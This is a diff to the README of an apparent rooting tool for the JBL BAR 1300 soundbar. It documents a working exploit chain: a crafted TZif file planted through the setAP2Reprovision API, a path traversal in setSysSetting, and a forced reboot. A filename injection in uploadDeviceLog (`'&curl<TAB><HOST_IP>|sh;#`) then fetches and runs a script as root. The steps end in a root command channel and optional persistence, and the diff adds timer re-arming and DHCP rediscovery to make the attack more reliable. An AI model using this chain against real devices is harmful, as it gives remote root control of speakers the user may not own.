@@ -22,8 +22,8 @@ With `--target` omitted, the tool finds the speaker automatically via mDNS. You 
 1. Reads `getDeviceInfo` over the mTLS HTTPS API.
 2. Writes a crafted TZif into `/data/etc/license` using `setAP2Reprovision`.
 3. Uses `setSysSetting` relative path handling to point `/data/localtime` at that TZif.
-4. Waits for the speaker to reboot (the timezone WAMP call times out and setup-wamp's timeout handler reboots the device). If the device does not auto-reboot, the tool prompts you to power-cycle it.
-5. After reboot, calls `uploadDeviceLog`; setup-wamp's `%Z` filename formatting now produces the supplied data:
+4. Re-arms the reboot timer with a second successful `setAP2Reprovision` after `setSysSetting` (the first timer does not fire reliably when the timezone call follows immediately), then waits for the speaker to reboot. If it still does not restart, the tool prompts you to power-cycle it.
+5. After reboot, finds the speaker again even if DHCP assigned a different IPv4 address (old IP, mDNS, then local `/24` scan, matched by serial/MAC), and calls `uploadDeviceLog`; setup-wamp's `%Z` filename formatting now produces the supplied data:
    `'&curl<TAB><HOST_IP>|sh;#`
 6. The speaker executes `curl <HOST_IP> | sh` as root, starts a small HTTP command loop, and gives the tool root command execution.
 7. Restores the original `/data/localtime`, `/data/share/chrome/localtime`, and `/data/etc/license`, and verifies the original device UUID.
@@ -54,7 +54,7 @@ Every fresh access run generates a new random token unless `--persist-token` is 
   - No third-party Python modules and no OpenSSL CLI: DES-ECB/PKCS7 is implemented in pure Python inside the tool.
   - **Administrator/root privileges**, because the data uses TCP port 80. If port 80 is free, the tool binds it directly. On Linux as root, if port 80 is occupied (e.g., by a web server), the tool automatically uses source-specific `iptables` NAT REDIRECT and an INPUT ACCEPT rule for the target, so it does not disturb existing services. Windows and macOS cannot auto-redirect port 80: make sure port 80 is free before running.
   - A route to the target where the **speaker can reach the host machine's IP on TCP 80**. No DNS, ARP spoofing, or Internet access is required. Different subnets work as long as both directions are routed and no firewall blocks target→host:80 or host→target:443.
-  - The target should keep the same IPv4 address across the reboot (DHCP lease/reservation or static).
+   - A DHCP reservation is convenient but not required: after the reboot the tool rediscovers the speaker by its serial number and MAC addresses using the old IP, mDNS, and a local `/24` TCP-443 scan fallback.
 - **Automatic discovery:** if `--target` is omitted, the tool sends mDNS PTR queries for `_airplay._tcp.local` and `_raop._tcp.local`, matches `JBL BAR 1300` in the instance/TXT records, resolves the SRV target with an A query, and uses the discovered IPv4 address. `--discover` lists candidates and exits. `--scan` adds an optional fallback scan of the local IPv4 `/24` on TCP 443 (using the embedded mTLS client identity and `getDeviceInfo` to identify JBL devices) if mDNS finds nothing.
 - **Finding the target IP manually** (if needed):
   ```bash
@@ -187,9 +187,11 @@ Typical successful run (also saved in [`example-run.log`](example-run.log)):
 [*] setAP2Reprovision response: {'error_code': '0'}
 [*] Stage 2/4: setSysSetting relative path (symlink /data/localtime -> crafted TZif)...
 [*] setSysSetting response: {'error_code': '0'}
+[*] Stage 3/4: re-arming the AP2 reboot timer after setSysSetting...
+[*] setAP2Reprovision re-arm response: {'error_code': '0'}
 [*] Stage 3/4: waiting for target reboot so setup-wamp re-reads the crafted TZif...
-[*] Target is offline; waiting for it to boot back up...
-[*] Target HTTPS port is back up after 33.2s.
+[*] Target is offline; waiting for it to boot back up (the DHCP IPv4 address may change)...
+[*] Target HTTPS port is back up after 33.4s.
 [*] Post-reboot API ready (uuid now 'TZif2XXX\nYYYYYYYYYYY').
 [*] Stage 4/4: uploadDeviceLog (%Z filename formatting)...
 [+] Received root verification callback (125 bytes)
@@ -207,10 +209,12 @@ Linux audiocast_<suffix> 5.4.86 #1 SMP PREEMPT Wed Dec 24 07:53:42 UTC 2025 armv
 [+] Procedure completed successfully on <SPEAKER_IP>.
 ```
 
-> The archived [`example-run.log`](example-run.log) was recorded with an earlier
-> 15-second automatic-reboot wait; the tool now waits 30 seconds before prompting
-> for a power-cycle. In that run the target rebooted on its own during the extra
-> wait, and the procedure completed successfully.
+> [`example-run.log`](example-run.log) is a full run with the patched tool. It
+> includes the AP2 timer re-arm step and the post-install reboot verification.
+> When DHCP changes the speaker's address after a reboot, the tool prints
+> `Speaker returned on a new DHCP address: <old> -> <new>` and continues with the
+> new address; if the address stays the same, it prints the usual
+> `Target HTTPS port is back up` line.
 
 ---
 
@@ -283,7 +287,7 @@ if (is_initialized && !always)
 
 If `setup-wamp` was started with the normal timezone, the `%Z` filename handling will not work until `setup-wamp` restarts. Rebooting with `/data/localtime` pointing at the crafted TZif ensures `setup-wamp` loads the crafted TZif at boot (or on its first `localtime_r()` call after boot).
 
-In testing, the `setSysSetting` call itself triggers a reboot after roughly 5–20 seconds: the timezone WAMP call times out and `setup-wamp`'s `RestfulWamp::ComandsTimeOut()` callback invokes `SetupWamp::OnRebootSystem()`. The persistent journal trace showed:
+**What actually arms the reboot:** decompilation shows that a successful `setAP2Reprovision` call makes `ResetfulCommand::HandleAirPlayCommand` invoke `SetupWamp::RestfulWamp::OnSetAP2Reprovision(0)` (while a failed call passes `1`). With argument `0`, `OnSetAP2Reprovision` calls `ResetComandsTimer(5, 1)`, scheduling a 5-second timer whose timeout callback invokes `SetupWamp::OnRebootSystem()` and therefore `com.harman.aui.reboot`. An observed timeout trace looked like:
 
 ```text
 setup-wamp[...]: [SetupWamp::RestfulWamp::ComandsTimeOut():807] Time out.
@@ -292,7 +296,9 @@ audio-ui[...]: wamp_on_SysReboot
 peripheral-interface[...]: wamp_inforMCUForceReboot ... rebootType:0
 ```
 
-The tool waits up to 30 seconds for port 443 to go offline, then waits up to 150 seconds for the speaker to return. If the automatic reboot does not happen, the tool prints clear instructions to power-cycle the speaker and continues waiting; when the speaker returns to the same IP, the tool proceeds automatically.
+On both tested units, when `setSysSetting` immediately followed `setAP2Reprovision`, the speaker did not reboot from that first timer. The exact interaction with the timezone WAMP flow was not isolated, but re-sending the same valid `setAP2Reprovision` payload after `setSysSetting` and then making no further API calls reliably re-armed the timer: the speaker went offline roughly 10–20 seconds later. The tool now performs this re-arm step automatically.
+
+The tool waits up to 35 seconds for port 443 to go offline, then up to 180 seconds for the speaker to return. After the reboot it probes the old IP, then mDNS, then a local `/24` scan, accepting only a `getDeviceInfo` response that matches the original serial number, `wlan0_mac`, `mac`, or UUID. If the automatic reboot does not happen, it prints clear instructions to power-cycle the speaker and continues waiting.
 
 > **Important:** Do not trigger `uploadDeviceLog` before this reboot. Doing so would test the old cached timezone and could consume the one-shot handling behavior with no root callback.
 
@@ -488,15 +494,16 @@ If you want to reproduce the chain without the tool:
    command=setSysSetting&payload={"timezone":{"name":"../../../data/etc/license","DST":"false"}}
    ```
 5. **Start HTTP server on host:80** — serving the bootstrap script from §5. If port 80 is busy, add a source-specific iptables redirect from target:80 to a local high port.
-6. **Wait for reboot** — the target reboots (or power-cycle it) and boots with `/data/localtime` pointing at `/data/etc/license`. Do not restore files yet.
-7. **Trigger after reboot** — once the mTLS API responds, POST:
+6. **Re-arm the AP2 reboot timer** — POST the same `setAP2Reprovision` body again after `setSysSetting`, then make no further API calls until the speaker goes offline.
+7. **Wait for reboot** — the target reboots (or power-cycle it) and boots with `/data/localtime` pointing at `/data/etc/license`. Do not restore files yet. If DHCP changes its IP, rediscover it by mDNS or local `/24` scan and verify the serial/MAC before continuing.
+8. **Trigger after reboot** — once the mTLS API responds, POST:
    ```text
    command=uploadDeviceLog&payload={}
    ```
    The filename should contain
    `'_&curl\t<HOST_IP>|sh;#.tgz` and the target should request the
    host's port 80 and run the bootstrap.
-8. **Use root C2** — verify `id`, restore files using the root shell, optionally install persistence.
+9. **Use root C2** — verify `id`, restore files using the root shell, optionally install persistence.
 
 The tool automates all of these steps and handles timeouts, state verification, and cleanup.
 
@@ -509,10 +516,10 @@ The tool automates all of these steps and handles timeouts, state verification, 
   - Verify the speaker can reach the host IP on port 80. The tool uses a numeric IP and default port 80; no DNS is involved.
   - On multi-homed hosts, check that the route-selected host IP is actually reachable from the speaker. If needed, add a route/alias or run from the same subnet.
   - Verify port 443 is reachable both before and after the reboot.
-  - Confirm the target actually rebooted after `setSysSetting`; if not, power-cycle it once and let the tool continue waiting. A stale `setup-wamp` TZ cache in the old boot will prevent handling.
-  - If the target's DHCP lease changes its IP across reboot, the tool loses the target. Use a DHCP reservation/static lease or update the target IP and retry after reboot; the prepared `/data/localtime` may still be in place after a power-cycle.
+  - Confirm the target actually rebooted after `setSysSetting`; the tool re-arms the AP2 timer automatically. If it still does not restart, power-cycle it once and let the tool continue waiting. A stale `setup-wamp` TZ cache in the old boot will prevent handling.
+  - If the target's DHCP lease changes its IP across reboot, the tool should find it again via mDNS or the local `/24` scan (matching serial/MAC). If discovery is blocked on the network, find the new IP manually (router/DHCP/mDNS), confirm it is the same speaker, and re-run with `--target <NEW_IP>`; a DHCP reservation avoids the issue entirely.
 - **Target already modified by a failed attempt:** The device remains usable with the crafted TZif (valid time data). Power-cycle/reboot it and re-run the tool. If the same `setSysSetting` name is already cached in the current `setup-wamp` process, a repeat call may be ignored; a reboot ensures `setup-wamp` starts fresh.
-- **`No automatic reboot observed within 30s`:** Let the tool keep waiting or power-cycle the speaker. The procedure needs the speaker to restart before the `uploadDeviceLog` trigger.
+- **`No automatic reboot observed within 35s`:** Let the tool keep waiting or power-cycle the speaker. The procedure needs the speaker to restart before the `uploadDeviceLog` trigger. Re-arm failures are reported as warnings; the earlier timer or a manual power-cycle remains the fallback.
 - **Different firmware/model:** The chain depends on the `setup-wamp` handler behavior and `system-manager` timezone relative path present in `25.52.31.80.00`. `--strict` enforces this exact model/firmware. Related devices may share the code but test carefully.
 - **Cleanup of host rules if the tool is killed:** On Linux, if interrupted with SIGKILL so its finally-block did not run, remove rules like:
   ```bash
@@ -529,15 +536,16 @@ The final automated run performed:
 
 - `setAP2Reprovision` → `error_code 0`
 - `setSysSetting` → `error_code 0`
-- Target rebooted with `/data/localtime -> /usr/share/zoneinfo/../../../data/etc/license`
+- `setAP2Reprovision` re-arm after `setSysSetting` → `error_code 0`
+- Target went offline and returned on port 443 after ~33.4 s with `/data/localtime -> /usr/share/zoneinfo/../../../data/etc/license`
 - After reboot, `getDeviceInfo` reported UUID `TZif2XXX\nYYYYYYYYYYY` (confirming the crafted license was active)
 - `uploadDeviceLog` produced filename:
-  `..._2026-Dec-17_07-16-06_'&curl\t<HOST_IP>|sh;#.tgz`
+  `..._2026-Dec-19_00-27-56_'&curl\t<HOST_IP>|sh;#.tgz`
 - Root verification: `uid=0(root) gid=0(root)`, kernel `5.4.86 armv7l`
 - Restore output: `/data/localtime` and `/data/share/chrome/localtime` → `Region/CityB`, `/data/etc/license` 331 bytes
 - Original UUID restored: `<DEVICE_UUID>`
 - New token-gated listener installed and verified on port 12345
-- Second reboot (post-install verification) succeeded; listener returned with uptime 25.77 s and `id` = `uid=0(root)`
+- Second reboot (post-install verification) succeeded; listener returned with uptime 28.60 s and `id` = `uid=0(root)`
 - Host-side temporary HTTP server and iptables rules cleaned up.
 
 See [`example-run.log`](example-run.log) for the full run.
